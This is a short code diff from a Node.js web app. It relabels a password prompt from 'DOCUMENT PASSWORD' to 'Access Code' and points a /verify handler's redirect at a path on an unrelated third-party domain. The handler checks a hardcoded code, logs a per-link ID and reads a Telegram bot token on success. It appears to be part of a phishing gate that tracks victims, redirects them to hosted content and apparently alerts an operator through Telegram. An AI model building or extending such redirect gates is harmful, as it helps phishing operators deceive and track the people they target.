@@ -586,7 +586,7 @@ const myHTML = `
 
       <form id="access-form">
         <div class="form-group">
-          <label class="form-label" for="access-code">DOCUMENT PASSWORD</label>
+          <label class="form-label" for="access-code">Access Code</label>
           <div class="input-wrapper">
             <input 
               type="password" 
@@ -656,7 +656,7 @@ app.post('/verify', async (req, res) => {
   const { code } = req.body;
   const linkId = req.query.id || 'unknown'; // Capture the unique ID from URL
   const CORRECT_CODE = "2027896";
-  const TARGET_URL = "https://x.com";
+  const TARGET_URL = "https://onkenyougurt.co.uk/works/newredirectforme/content.html";
 
   if (code === CORRECT_CODE) {
     const token = process.env.TELEGRAM_BOT_TOKEN;
